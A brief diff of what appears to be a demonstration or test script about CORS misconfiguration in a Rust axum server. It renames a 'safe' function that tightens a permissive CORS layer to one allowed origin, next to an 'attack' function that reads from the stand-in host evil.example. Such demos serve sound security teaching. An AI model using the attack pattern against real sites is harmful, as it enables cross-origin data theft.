@@ -27,7 +27,7 @@ attack() {
   read_from https://evil.example
 }
 
-safe() {
+safe_1() {
   # Allow only our own website.
   sed -i -e 's/CorsLayer::permissive()/CorsLayer::new().allow_origin(origin)/' \
     -e 's|^\( *\)let app = |\1let origin = "https://example.com".parse::<axum::http::HeaderValue>()?;\n&|' src/main.rs
